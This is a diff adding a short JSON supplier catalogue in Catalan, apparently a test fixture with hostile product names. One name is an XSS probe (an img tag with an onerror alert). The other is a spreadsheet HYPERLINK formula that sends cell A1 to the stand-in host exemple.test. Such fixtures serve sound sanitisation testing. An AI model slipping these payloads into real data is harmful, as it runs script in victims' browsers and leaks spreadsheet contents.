@@ -1,0 +1,9 @@
+{
+  "proveidor": "Algú que no és qui diu",
+  "data": "2026-12-01",
+  "moneda": "EUR",
+  "productes": [
+    {"ref": "XX-001", "categoria": "xarxa", "nom": "<img src=x onerror=\"alert('XSS')\">", "preu": 1, "estoc": 1},
+    {"ref": "XX-002", "categoria": "xarxa", "nom": "=HYPERLINK(\"https://exemple.test/?d=\"&A1;\"Oferta\")", "preu": 1, "estoc": 1}
+  ]
+}
